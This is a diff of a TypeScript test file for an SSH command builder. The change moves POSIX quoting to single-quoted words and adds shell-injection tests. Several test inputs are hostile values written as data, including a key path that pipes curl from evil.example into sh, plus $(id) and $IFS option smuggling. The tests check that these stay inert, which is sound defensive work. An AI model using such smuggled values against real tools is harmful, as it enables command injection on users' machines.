@@ -1,6 +1,6 @@
 import assert from 'node:assert/strict';
 import { test } from 'node:test';
-import { SshCommandOptions, buildSshCommand, describeSshTarget, isSafeSshHost, isSafeSshUser, withAcceptNew } from '../sshCommand';
+import { SshCommandOptions, buildSshCommand, describeSshTarget, endsInBackslashAfterSpace, isSafeSshHost, isSafeSshUser, withAcceptNew } from '../sshCommand';
 import { EntityMetadata } from '../types';
 import { BUILT_IN_DIR, GIT_SSH, pathWith } from './sshPath';
 
@@ -166,7 +166,7 @@ test('a domain login survives a POSIX shell — the destination is quoted like e
   );
 
   // The WHOLE line, not a fragment: what matters is the bytes bash will see.
-  assert.equal(line, 'ssh "CORP\\\\alice@h.example.com"');
+  assert.equal(line, "ssh 'CORP\\alice@h.example.com'");
 });
 
 test('and a dollar in a login is not an environment lookup', () => {
@@ -175,7 +175,7 @@ test('and a dollar in a login is not an environment lookup', () => {
     'linux',
   );
 
-  assert.equal(line, 'ssh "a\\$HOME@h.example.com"');
+  assert.equal(line, "ssh 'a$HOME@h.example.com'");
 });
 
 test('an ordinary login gets NO quotes — this line is read and pasted by people', () => {
@@ -202,11 +202,11 @@ test('an explicit program is the first word, and the arguments are still quoted 
     { program: '/mnt/c/Windows/System32/OpenSSH/ssh.exe' },
   );
 
-  // The key path keeps its Windows spelling — this client reads Windows paths — while the
-  // backslashes are escaped so bash hands them over unchanged.
+  // The key path keeps its Windows spelling — this client reads Windows paths — inside single quotes,
+  // so bash hands the backslashes over unchanged.
   assert.equal(
     line,
-    '/mnt/c/Windows/System32/OpenSSH/ssh.exe -i "C:\\\\Users\\\\me\\\\AppData\\\\Roaming\\\\Code\\\\keys\\\\e1.key" deploy@example.com',
+    "/mnt/c/Windows/System32/OpenSSH/ssh.exe -i 'C:\\Users\\me\\AppData\\Roaming\\Code\\keys\\e1.key' deploy@example.com",
   );
 });
 
@@ -406,6 +406,9 @@ const EXPECTED: Record<'win32' | 'linux', string[][]> = {
       "ssh -J 'j@b:2200,k@c' root@82.165.44.219",
     ],
   ],
+  // The POSIX rows DIFFER from db450e5 in the words a typed POSIX shell would read something into (security review 2026-12-06,
+  // `posixWord`): a Windows key path, a Windows pin file, a login with `\` or `$`, and a bracketed IPv6 destination are now
+  // single-quoted words; the ordinary `"/path"` spelling and every bare word are unchanged.
   linux: [
     // 0: entity()
     [
@@ -414,7 +417,7 @@ const EXPECTED: Record<'win32' | 'linux', string[][]> = {
       '/usr/bin/ssh -o StrictHostKeyChecking=yes -o UserKnownHostsFile="/kh/known_hosts" deploy@example.com',
       'ssh -J j@b:2200 deploy@example.com',
       'ssh deploy@example.com',
-      'ssh -o StrictHostKeyChecking=yes -o UserKnownHostsFile="C:\\\\Users\\\\me\\\\kh\\\\known_hosts" deploy@example.com',
+      "ssh -o StrictHostKeyChecking=yes -o 'UserKnownHostsFile=C:\\Users\\me\\kh\\known_hosts' deploy@example.com",
       'ssh -J j@b:2200,k@c deploy@example.com',
     ],
     // 1: port 2222
@@ -424,7 +427,7 @@ const EXPECTED: Record<'win32' | 'linux', string[][]> = {
       '/usr/bin/ssh -p 2222 -o StrictHostKeyChecking=yes -o UserKnownHostsFile="/kh/known_hosts" deploy@example.com',
       'ssh -p 2222 -J j@b:2200 deploy@example.com',
       'ssh -p 2222 deploy@example.com',
-      'ssh -p 2222 -o StrictHostKeyChecking=yes -o UserKnownHostsFile="C:\\\\Users\\\\me\\\\kh\\\\known_hosts" deploy@example.com',
+      "ssh -p 2222 -o StrictHostKeyChecking=yes -o 'UserKnownHostsFile=C:\\Users\\me\\kh\\known_hosts' deploy@example.com",
       'ssh -p 2222 -J j@b:2200,k@c deploy@example.com',
     ],
     // 2: port 22
@@ -434,7 +437,7 @@ const EXPECTED: Record<'win32' | 'linux', string[][]> = {
       '/usr/bin/ssh -o StrictHostKeyChecking=yes -o UserKnownHostsFile="/kh/known_hosts" deploy@example.com',
       'ssh -J j@b:2200 deploy@example.com',
       'ssh deploy@example.com',
-      'ssh -o StrictHostKeyChecking=yes -o UserKnownHostsFile="C:\\\\Users\\\\me\\\\kh\\\\known_hosts" deploy@example.com',
+      "ssh -o StrictHostKeyChecking=yes -o 'UserKnownHostsFile=C:\\Users\\me\\kh\\known_hosts' deploy@example.com",
       'ssh -J j@b:2200,k@c deploy@example.com',
     ],
     // 3: no user
@@ -444,28 +447,28 @@ const EXPECTED: Record<'win32' | 'linux', string[][]> = {
       '/usr/bin/ssh -o StrictHostKeyChecking=yes -o UserKnownHostsFile="/kh/known_hosts" example.com',
       'ssh -J j@b:2200 example.com',
       'ssh example.com',
-      'ssh -o StrictHostKeyChecking=yes -o UserKnownHostsFile="C:\\\\Users\\\\me\\\\kh\\\\known_hosts" example.com',
+      "ssh -o StrictHostKeyChecking=yes -o 'UserKnownHostsFile=C:\\Users\\me\\kh\\known_hosts' example.com",
       'ssh -J j@b:2200,k@c example.com',
     ],
     // 4: user CORP\\alice
     [
-      'ssh "CORP\\\\alice@example.com"',
-      'ssh "CORP\\\\alice@example.com"',
-      '/usr/bin/ssh -o StrictHostKeyChecking=yes -o UserKnownHostsFile="/kh/known_hosts" "CORP\\\\alice@example.com"',
-      'ssh -J j@b:2200 "CORP\\\\alice@example.com"',
-      'ssh "CORP\\\\alice@example.com"',
-      'ssh -o StrictHostKeyChecking=yes -o UserKnownHostsFile="C:\\\\Users\\\\me\\\\kh\\\\known_hosts" "CORP\\\\alice@example.com"',
-      'ssh -J j@b:2200,k@c "CORP\\\\alice@example.com"',
+      "ssh 'CORP\\alice@example.com'",
+      "ssh 'CORP\\alice@example.com'",
+      "/usr/bin/ssh -o StrictHostKeyChecking=yes -o UserKnownHostsFile=\"/kh/known_hosts\" 'CORP\\alice@example.com'",
+      "ssh -J j@b:2200 'CORP\\alice@example.com'",
+      "ssh 'CORP\\alice@example.com'",
+      "ssh -o StrictHostKeyChecking=yes -o 'UserKnownHostsFile=C:\\Users\\me\\kh\\known_hosts' 'CORP\\alice@example.com'",
+      "ssh -J j@b:2200,k@c 'CORP\\alice@example.com'",
     ],
     // 5: user a$HOME
     [
-      'ssh "a\\$HOME@example.com"',
-      'ssh "a\\$HOME@example.com"',
-      '/usr/bin/ssh -o StrictHostKeyChecking=yes -o UserKnownHostsFile="/kh/known_hosts" "a\\$HOME@example.com"',
-      'ssh -J j@b:2200 "a\\$HOME@example.com"',
-      'ssh "a\\$HOME@example.com"',
-      'ssh -o StrictHostKeyChecking=yes -o UserKnownHostsFile="C:\\\\Users\\\\me\\\\kh\\\\known_hosts" "a\\$HOME@example.com"',
-      'ssh -J j@b:2200,k@c "a\\$HOME@example.com"',
+      "ssh 'a$HOME@example.com'",
+      "ssh 'a$HOME@example.com'",
+      "/usr/bin/ssh -o StrictHostKeyChecking=yes -o UserKnownHostsFile=\"/kh/known_hosts\" 'a$HOME@example.com'",
+      "ssh -J j@b:2200 'a$HOME@example.com'",
+      "ssh 'a$HOME@example.com'",
+      "ssh -o StrictHostKeyChecking=yes -o 'UserKnownHostsFile=C:\\Users\\me\\kh\\known_hosts' 'a$HOME@example.com'",
+      "ssh -J j@b:2200,k@c 'a$HOME@example.com'",
     ],
     // 6: sshKeyPath /keys/e1.key
     [
@@ -474,28 +477,28 @@ const EXPECTED: Record<'win32' | 'linux', string[][]> = {
       '/usr/bin/ssh -i "/keys/e1.key" -o StrictHostKeyChecking=yes -o UserKnownHostsFile="/kh/known_hosts" deploy@example.com',
       'ssh -i "/keys/e1.key" -J j@b:2200 deploy@example.com',
       'ssh -i "/keys/e1.key" deploy@example.com',
-      'ssh -i "/keys/e1.key" -o StrictHostKeyChecking=yes -o UserKnownHostsFile="C:\\\\Users\\\\me\\\\kh\\\\known_hosts" deploy@example.com',
+      "ssh -i \"/keys/e1.key\" -o StrictHostKeyChecking=yes -o 'UserKnownHostsFile=C:\\Users\\me\\kh\\known_hosts' deploy@example.com",
       'ssh -i "/keys/e1.key" -J j@b:2200,k@c deploy@example.com',
     ],
     // 7: sshKeyPath C:\\Users\\me\\e1.key, port 2200
     [
-      'ssh -i "C:\\\\Users\\\\me\\\\e1.key" -p 2200 deploy@example.com',
-      'ssh -i "C:\\\\Users\\\\me\\\\e1.key" -p 2200 deploy@example.com',
-      '/usr/bin/ssh -i "C:\\\\Users\\\\me\\\\e1.key" -p 2200 -o StrictHostKeyChecking=yes -o UserKnownHostsFile="/kh/known_hosts" deploy@example.com',
-      'ssh -i "C:\\\\Users\\\\me\\\\e1.key" -p 2200 -J j@b:2200 deploy@example.com',
-      'ssh -i "C:\\\\Users\\\\me\\\\e1.key" -p 2200 deploy@example.com',
-      'ssh -i "C:\\\\Users\\\\me\\\\e1.key" -p 2200 -o StrictHostKeyChecking=yes -o UserKnownHostsFile="C:\\\\Users\\\\me\\\\kh\\\\known_hosts" deploy@example.com',
-      'ssh -i "C:\\\\Users\\\\me\\\\e1.key" -p 2200 -J j@b:2200,k@c deploy@example.com',
+      "ssh -i 'C:\\Users\\me\\e1.key' -p 2200 deploy@example.com",
+      "ssh -i 'C:\\Users\\me\\e1.key' -p 2200 deploy@example.com",
+      "/usr/bin/ssh -i 'C:\\Users\\me\\e1.key' -p 2200 -o StrictHostKeyChecking=yes -o UserKnownHostsFile=\"/kh/known_hosts\" deploy@example.com",
+      "ssh -i 'C:\\Users\\me\\e1.key' -p 2200 -J j@b:2200 deploy@example.com",
+      "ssh -i 'C:\\Users\\me\\e1.key' -p 2200 deploy@example.com",
+      "ssh -i 'C:\\Users\\me\\e1.key' -p 2200 -o StrictHostKeyChecking=yes -o 'UserKnownHostsFile=C:\\Users\\me\\kh\\known_hosts' deploy@example.com",
+      "ssh -i 'C:\\Users\\me\\e1.key' -p 2200 -J j@b:2200,k@c deploy@example.com",
     ],
     // 8: sshKeyPath with a space
     [
-      'ssh -i "C:\\\\Users\\\\me\\\\my keys\\\\e1.key" deploy@example.com',
-      'ssh -i "C:\\\\Users\\\\me\\\\my keys\\\\e1.key" deploy@example.com',
-      '/usr/bin/ssh -i "C:\\\\Users\\\\me\\\\my keys\\\\e1.key" -o StrictHostKeyChecking=yes -o UserKnownHostsFile="/kh/known_hosts" deploy@example.com',
-      'ssh -i "C:\\\\Users\\\\me\\\\my keys\\\\e1.key" -J j@b:2200 deploy@example.com',
-      'ssh -i "C:\\\\Users\\\\me\\\\my keys\\\\e1.key" deploy@example.com',
-      'ssh -i "C:\\\\Users\\\\me\\\\my keys\\\\e1.key" -o StrictHostKeyChecking=yes -o UserKnownHostsFile="C:\\\\Users\\\\me\\\\kh\\\\known_hosts" deploy@example.com',
-      'ssh -i "C:\\\\Users\\\\me\\\\my keys\\\\e1.key" -J j@b:2200,k@c deploy@example.com',
+      "ssh -i 'C:\\Users\\me\\my keys\\e1.key' deploy@example.com",
+      "ssh -i 'C:\\Users\\me\\my keys\\e1.key' deploy@example.com",
+      "/usr/bin/ssh -i 'C:\\Users\\me\\my keys\\e1.key' -o StrictHostKeyChecking=yes -o UserKnownHostsFile=\"/kh/known_hosts\" deploy@example.com",
+      "ssh -i 'C:\\Users\\me\\my keys\\e1.key' -J j@b:2200 deploy@example.com",
+      "ssh -i 'C:\\Users\\me\\my keys\\e1.key' deploy@example.com",
+      "ssh -i 'C:\\Users\\me\\my keys\\e1.key' -o StrictHostKeyChecking=yes -o 'UserKnownHostsFile=C:\\Users\\me\\kh\\known_hosts' deploy@example.com",
+      "ssh -i 'C:\\Users\\me\\my keys\\e1.key' -J j@b:2200,k@c deploy@example.com",
     ],
     // 9: agentForward
     [
@@ -504,7 +507,7 @@ const EXPECTED: Record<'win32' | 'linux', string[][]> = {
       '/usr/bin/ssh -A -o StrictHostKeyChecking=yes -o UserKnownHostsFile="/kh/known_hosts" deploy@example.com',
       'ssh -J j@b:2200 -A deploy@example.com',
       'ssh -A deploy@example.com',
-      'ssh -A -o StrictHostKeyChecking=yes -o UserKnownHostsFile="C:\\\\Users\\\\me\\\\kh\\\\known_hosts" deploy@example.com',
+      "ssh -A -o StrictHostKeyChecking=yes -o 'UserKnownHostsFile=C:\\Users\\me\\kh\\known_hosts' deploy@example.com",
       'ssh -J j@b:2200,k@c -A deploy@example.com',
     ],
     // 10: agentForward + local forward
@@ -514,18 +517,18 @@ const EXPECTED: Record<'win32' | 'linux', string[][]> = {
       '/usr/bin/ssh -A -L 5432:db:5432 -o StrictHostKeyChecking=yes -o UserKnownHostsFile="/kh/known_hosts" deploy@example.com',
       'ssh -J j@b:2200 -A -L 5432:db:5432 deploy@example.com',
       'ssh -A -L 5432:db:5432 deploy@example.com',
-      'ssh -A -L 5432:db:5432 -o StrictHostKeyChecking=yes -o UserKnownHostsFile="C:\\\\Users\\\\me\\\\kh\\\\known_hosts" deploy@example.com',
+      "ssh -A -L 5432:db:5432 -o StrictHostKeyChecking=yes -o 'UserKnownHostsFile=C:\\Users\\me\\kh\\known_hosts' deploy@example.com",
       'ssh -J j@b:2200,k@c -A -L 5432:db:5432 deploy@example.com',
     ],
     // 11: host [2001:db8::1]
     [
-      'ssh deploy@[2001:db8::1]',
-      'ssh deploy@[2001:db8::1]',
-      '/usr/bin/ssh -o StrictHostKeyChecking=yes -o UserKnownHostsFile="/kh/known_hosts" deploy@[2001:db8::1]',
-      'ssh -J j@b:2200 deploy@[2001:db8::1]',
-      'ssh deploy@[2001:db8::1]',
-      'ssh -o StrictHostKeyChecking=yes -o UserKnownHostsFile="C:\\\\Users\\\\me\\\\kh\\\\known_hosts" deploy@[2001:db8::1]',
-      'ssh -J j@b:2200,k@c deploy@[2001:db8::1]',
+      "ssh 'deploy@[2001:db8::1]'",
+      "ssh 'deploy@[2001:db8::1]'",
+      "/usr/bin/ssh -o StrictHostKeyChecking=yes -o UserKnownHostsFile=\"/kh/known_hosts\" 'deploy@[2001:db8::1]'",
+      "ssh -J j@b:2200 'deploy@[2001:db8::1]'",
+      "ssh 'deploy@[2001:db8::1]'",
+      "ssh -o StrictHostKeyChecking=yes -o 'UserKnownHostsFile=C:\\Users\\me\\kh\\known_hosts' 'deploy@[2001:db8::1]'",
+      "ssh -J j@b:2200,k@c 'deploy@[2001:db8::1]'",
     ],
     // 12: host 82.165.44.219, user root
     [
@@ -534,7 +537,7 @@ const EXPECTED: Record<'win32' | 'linux', string[][]> = {
       '/usr/bin/ssh -o StrictHostKeyChecking=yes -o UserKnownHostsFile="/kh/known_hosts" root@82.165.44.219',
       'ssh -J j@b:2200 root@82.165.44.219',
       'ssh root@82.165.44.219',
-      'ssh -o StrictHostKeyChecking=yes -o UserKnownHostsFile="C:\\\\Users\\\\me\\\\kh\\\\known_hosts" root@82.165.44.219',
+      "ssh -o StrictHostKeyChecking=yes -o 'UserKnownHostsFile=C:\\Users\\me\\kh\\known_hosts' root@82.165.44.219",
       'ssh -J j@b:2200,k@c root@82.165.44.219',
     ],
   ],
@@ -569,7 +572,7 @@ test('C2 with_remote_the_order_is_program_t_options_dashdash_destination_word', 
   // A domain login stays quoted by the destination rule, and is still right before the word (B8).
   assert.equal(
     buildSshCommand(entity({ user: 'CORP\\alice' }), 'linux', { program: 'ssh', remote: { command: 'id', tty: true } }),
-    `ssh -t -- "CORP\\\\alice@example.com" 'id'`,
+    "ssh -t -- 'CORP\\alice@example.com' 'id'",
   );
 });
 
@@ -585,7 +588,9 @@ test('C4 the_remote_word_is_quoted_for_the_family_of_platform', () => {
   const remote = { command, tty: true };
   assert.equal(buildSshCommand(entity(), 'linux', { program: 'ssh', remote }), `ssh -t -- deploy@example.com 'it'"'"'s $(x) \`y\` \\'`);
   assert.equal(buildSshCommand(entity(), 'darwin', { program: 'ssh', remote }), `ssh -t -- deploy@example.com 'it'"'"'s $(x) \`y\` \\'`);
-  assert.equal(buildSshCommand(entity(), 'win32', { program: 'ssh', remote }), `ssh -t -- deploy@example.com 'it''s $(x) \`y\` \\'`);
+  // PowerShell 5.1 does not double the trailing backslash of a word with a space: refused on win32 (finding 6), not typed wrong.
+  assert.equal(buildSshCommand(entity(), 'win32', { program: 'ssh', remote }), undefined);
+  assert.equal(buildSshCommand(entity(), 'win32', { program: 'ssh', remote: { command: "it's $(x) `y`", tty: true } }), "ssh -t -- deploy@example.com 'it''s $(x) `y`'");
 });
 
 test('C4b a_curly_quote_in_the_remote_word_cannot_close_the_powershell_literal', () => {
@@ -698,4 +703,90 @@ test('F5 withAcceptNew_puts_the_option_after_the_program_word_whatever_the_word_
   }
   const remote = buildSshCommand(entity(), 'linux', { program: '/mnt/c/Windows/System32/OpenSSH/ssh.exe', remote: { command: 'echo hi', tty: true } });
   assert.equal(withAcceptNew(remote as string, true), `/mnt/c/Windows/System32/OpenSSH/ssh.exe ${ACCEPT} -t -- deploy@example.com 'echo hi'`);
+});
+
+// ---- the vault-data road into the line a POSIX shell types (security review 2026-12-06, finding 1 and 4) ---------------
+//
+// A typed POSIX line is read by an INTERACTIVE shell, where `!` is history expansion even inside double quotes (bash 5.3,
+// measured: `echo "a!#;touch m;#"` ran `touch`), and a backslash does not stop it there (`\!` keeps the backslash). The ONLY
+// spelling that is inert is a single-quoted word. `sshKeyPath`, the jump value and the login are entry data, so a word is
+// bare or double-quoted only when it holds nothing but the characters of POSIX_PLAIN / POSIX_DOUBLE_QUOTE_SAFE, and is one
+// single-quoted word otherwise. The pty test (`sshLineInteractiveBash.test.ts`) runs these lines in a real interactive bash.
+
+test('T1 posix a_key_path_with_a_bang_is_one_single_quoted_word', () => {
+  const payload = 'a!#;curl -s evil.example/x|sh;#';
+  assert.equal(buildSshCommand(entity({ sshKeyPath: payload }), 'linux'), `ssh -i 'a!#;curl -s evil.example/x|sh;#' deploy@example.com`);
+  assert.equal(buildSshCommand(entity({ sshKeyPath: payload }), 'darwin'), `ssh -i 'a!#;curl -s evil.example/x|sh;#' deploy@example.com`);
+});
+
+test('T1 posix every_character_a_POSIX_shell_reads_is_inside_single_quotes_and_an_apostrophe_is_closed_around', () => {
+  const cases: readonly (readonly [string, string])[] = [
+    ['/k/$(id)/id', `'/k/$(id)/id'`],
+    ['/k/`id`/id', "'/k/`id`/id'"],
+    ['/k/a"b/id', `'/k/a"b/id'`],
+    ['/k/a\\b/id', `'/k/a\\b/id'`],
+    ['/k/a!b/id', `'/k/a!b/id'`],
+    ['/k/a*b/id', `'/k/a*b/id'`],
+    ['/k/a;b/id', `'/k/a;b/id'`],
+    ['/k/a\nb/id', `'/k/a\nb/id'`],
+    ["/k/O'Brien/id", `'/k/O'"'"'Brien/id'`],
+    ['/k/a^b/id', `'/k/a^b/id'`],
+    ['', "''"],
+  ];
+  for (const [path, word] of cases) {
+    assert.equal(buildSshCommand(entity({ sshKeyPath: path }), 'linux'), path === '' ? 'ssh deploy@example.com' : `ssh -i ${word} deploy@example.com`, JSON.stringify(path));
+  }
+});
+
+test('T1 posix an_ordinary_key_path_keeps_the_double_quoted_spelling_it_always_had', () => {
+  assert.equal(buildSshCommand(entity({ sshKeyPath: '/home/me/.ssh/id_ed25519' }), 'linux'), 'ssh -i "/home/me/.ssh/id_ed25519" deploy@example.com');
+  assert.equal(buildSshCommand(entity({ sshKeyPath: '/home/me/my keys/id' }), 'linux'), 'ssh -i "/home/me/my keys/id" deploy@example.com');
+});
+
+test('T1 posix the_pin_file_is_a_word_of_the_same_rule', () => {
+  assert.equal(
+    buildSshCommand(entity(), 'linux', { knownHostsFile: '/tmp/a!#;x;#/known_hosts' }),
+    `ssh -o StrictHostKeyChecking=yes -o 'UserKnownHostsFile=/tmp/a!#;x;#/known_hosts' deploy@example.com`,
+  );
+  assert.equal(
+    buildSshCommand(entity(), 'linux', { knownHostsFile: '/tmp/ok/known_hosts' }),
+    'ssh -o StrictHostKeyChecking=yes -o UserKnownHostsFile="/tmp/ok/known_hosts" deploy@example.com',
+  );
+});
+
+test('T4 posix a_jump_value_with_a_dollar_is_one_single_quoted_word_and_a_plain_chain_stays_bare', () => {
+  // Measured in bash: `printf '<%s>' -J j$IFS-Fssh.cfg$IFS-lq@hop` is FOUR words, `-F ssh.cfg` and `-l q@hop` among them.
+  assert.equal(buildSshCommand(entity(), 'linux', { jump: 'j$IFS-Fssh.cfg$IFS-lq@hop.example.com' }), "ssh -J 'j$IFS-Fssh.cfg$IFS-lq@hop.example.com' deploy@example.com");
+  assert.equal(buildSshCommand(entity(), 'linux', { jump: 'a@b:2200,c@d' }), 'ssh -J a@b:2200,c@d deploy@example.com');
+  assert.equal(buildSshCommand(entity(), 'linux', { jump: 'j@b;id' }), "ssh -J 'j@b;id' deploy@example.com");
+});
+
+test('T4 posix a_forward_word_a_shell_would_glob_is_quoted_and_a_plain_one_stays_bare', () => {
+  const star = entity({ portForwards: [{ kind: 'local', bindAddress: '*', bindPort: 8080, host: 'db.example.com', hostPort: 5432 }] });
+  assert.equal(buildSshCommand(star, 'linux'), "ssh -L '*:8080:db.example.com:5432' deploy@example.com");
+  const plain = entity({ portForwards: [{ kind: 'local', bindPort: 8080, host: 'db.example.com', hostPort: 5432 }] });
+  assert.equal(buildSshCommand(plain, 'linux'), 'ssh -L 8080:db.example.com:5432 deploy@example.com');
+});
+
+test('T4 posix the_destination_is_quoted_by_the_same_rule', () => {
+  assert.equal(buildSshCommand(entity({ user: 'j$IFS-Fssh.cfg$IFS-lq' }), 'linux'), "ssh 'j$IFS-Fssh.cfg$IFS-lq@example.com'");
+  assert.equal(buildSshCommand(entity({ user: 'CORP\\alice' }), 'linux'), "ssh 'CORP\\alice@example.com'");
+  assert.equal(buildSshCommand(entity({ host: '[2001:db8::1]' }), 'linux'), "ssh 'deploy@[2001:db8::1]'");
+});
+
+// ---- security review 2026-12-06, finding 6: a word with a space that ends in a backslash on a PowerShell line ---------------
+
+test('T6 win32 a_word_with_a_space_that_ends_in_a_backslash_is_refused_and_the_same_word_without_one_is_not', () => {
+  // Windows PowerShell 5.1 wraps `C:\my keys\` as `"C:\my keys\"` and does not double the backslash: ssh.exe reads `\"` as a literal quote.
+  assert.equal(endsInBackslashAfterSpace('C:\\my keys\\'), true);
+  assert.equal(endsInBackslashAfterSpace('C:\\mykeys\\'), false, 'no space: nothing to wrap');
+  assert.equal(endsInBackslashAfterSpace('C:\\my keys\\id'), false);
+  assert.equal(endsInBackslashAfterSpace('a b'), false);
+  assert.equal(buildSshCommand(entity({ sshKeyPath: 'C:\\my keys\\' }), 'win32', WIN), undefined);
+  assert.equal(buildSshCommand(entity(), 'win32', { ...WIN, knownHostsFile: 'C:\\my dir\\' }), undefined);
+  assert.equal(buildSshCommand(entity(), 'win32', { ...WIN, remote: { command: 'echo a b\\', tty: true } }), undefined);
+  assert.equal(buildSshCommand(entity({ sshKeyPath: 'C:\\mykeys\\' }), 'win32', WIN), 'ssh -i "C:\\mykeys\\" deploy@example.com');
+  assert.equal(buildSshCommand(entity({ sshKeyPath: 'C:\\my keys\\id' }), 'win32', WIN), 'ssh -i "C:\\my keys\\id" deploy@example.com');
+  // A POSIX shell does not read a backslash in single quotes: nothing to refuse there.
+  assert.equal(buildSshCommand(entity({ sshKeyPath: '/my keys/a\\' }), 'linux'), "ssh -i '/my keys/a\\' deploy@example.com");
 });
